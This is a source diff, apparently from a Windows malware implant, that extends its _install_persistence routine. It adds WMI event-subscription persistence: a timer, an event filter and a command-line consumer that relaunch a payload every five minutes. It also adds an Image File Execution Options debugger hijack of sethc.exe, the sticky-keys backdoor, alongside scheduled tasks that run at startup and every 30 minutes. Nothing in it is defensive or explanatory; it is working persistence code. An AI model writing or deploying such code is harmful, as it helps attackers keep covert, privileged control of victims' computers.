@@ -242,6 +242,76 @@ static void _persist_svc(const WCHAR* path, const WCHAR* name) {
     pRegCloseKey(k);
 }
 
+#include <wbemcli.h>
+#pragma comment(lib, "ole32")
+#pragma comment(lib, "oleaut32")
+
+static LONG _wb_put(IWbemServices* s, const WCHAR* cls, const WCHAR* const* kv, int n) {
+    BSTR cp = SysAllocString(cls);
+    IWbemClassObject* def = 0;
+    if (FAILED(s->GetObject(cp, 0, 0, &def, 0))) { SysFreeString(cp); return -1; }
+    SysFreeString(cp);
+    IWbemClassObject* o = 0;
+    LONG r = 0;
+    if (FAILED(def->SpawnInstance(0, &o))) { def->Release(); return -1; }
+    def->Release();
+    for (int i = 0; i < n; i += 2) {
+        VARIANT v; VariantInit(&v);
+        const WCHAR* val = kv[i + 1];
+        if (val[0] == L'#') { V_VT(&v) = VT_I4; V_I4(&v) = _wtoi(val + 1); }
+        else { V_VT(&v) = VT_BSTR; V_BSTR(&v) = SysAllocString(val); }
+        BSTR pn = SysAllocString(kv[i]);
+        if (FAILED(o->Put(pn, 0, &v, 0))) r = -1;
+        VariantClear(&v); SysFreeString(pn);
+    }
+    if (FAILED(s->PutInstance(o, 0, 0, 0))) r = -1;
+    o->Release();
+    return r;
+}
+
+
+static void _persist_wmi(const WCHAR* home) {
+    HRESULT ci = CoInitializeEx(0, COINIT_MULTITHREADED);
+    if (FAILED(ci) && ci != RPC_E_CHANGED_MODE) return;
+    IWbemLocator* loc = 0;
+    IWbemServices* s = 0;
+    do {
+        if (FAILED(CoCreateInstance(__uuidof(WbemLocator), 0, CLSCTX_INPROC_SERVER, __uuidof(IWbemLocator), (void**)&loc))) break;
+        BSTR ns = SysAllocString(L"ROOT\\SUBSCRIPTION");
+        HRESULT hr = loc->ConnectServer(ns, 0, 0, 0, 0, 0, 0, &s);
+        SysFreeString(ns);
+        if (FAILED(hr)) break;
+        CoSetProxyBlanket(s, RPC_C_AUTHN_WINNT, RPC_C_AUTHZ_NONE, 0, RPC_C_AUTHN_LEVEL_CALL, RPC_C_IMP_LEVEL_IMPERSONATE, 0, EOAC_NONE);
+        WCHAR tid[80], q[192], fp[128], cp[128];
+        lstrcpyW(tid, ID_SVC); lstrcatW(tid, L"_t");
+        lstrcpyW(q, L"SELECT * FROM __TimerEvent WHERE TimerID = '");
+        lstrcatW(q, tid); lstrcatW(q, L"'");
+        lstrcpyW(fp, L"__EventFilter.Name=\""); lstrcatW(fp, tid); lstrcatW(fp, L"\"");
+        lstrcpyW(cp, L"CommandLineEventConsumer.Name=\""); lstrcatW(cp, tid); lstrcatW(cp, L"\"");
+        const WCHAR* t1[] = { L"TimerId", tid, L"NumOfFires", L"#0", L"BetweenEvents", L"#300000", 0 };
+        const WCHAR* t2[] = { L"Name", tid, L"EventNamespace", L"root\\subscription", L"QueryLanguage", L"WQL", L"Query", q, 0 };
+        const WCHAR* t3[] = { L"Name", tid, L"CommandLineTemplate", home, 0 };
+        const WCHAR* t4[] = { L"Filter", fp, L"Consumer", cp, 0 };
+        _wb_put(s, L"__IntervalTimerInstruction", t1, 6);
+        _wb_put(s, L"__EventFilter", t2, 8);
+        _wb_put(s, L"CommandLineEventConsumer", t3, 4);
+        _wb_put(s, L"__FilterToConsumerBinding", t4, 4);
+    } while (0);
+    if (s) s->Release();
+    if (loc) loc->Release();
+    if (SUCCEEDED(ci)) CoUninitialize();
+}
+
+static void _persist_ifeo(const WCHAR* home) {
+    WCHAR kp[300];
+    lstrcpyW(kp, L"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe");
+    HKEY k;
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) return;
+    pRegSetValueExW(k, L"Debugger", 0, REG_SZ, (const BYTE*)home, (DWORD)((lstrlenW(home) + 1) * sizeof(WCHAR)));
+    pRegCloseKey(k);
+}
+
+
 void _install_persistence() {
     WCHAR pd[MAX_PATH];
     WCHAR p1[1024];
@@ -273,7 +343,8 @@ void _install_persistence() {
 
     if (p1[0]) {
         _task_create(p1, ID_SVC, L"/SC ONSTART");
-        _persist_svc(p1, ID_GUARD);
+        _persist_wmi(p1);
+        _persist_ifeo(p1);
     }
     if (p2[0]) _task_create(p2, ID_GUARD, L"/SC MINUTE /MO 30");
 
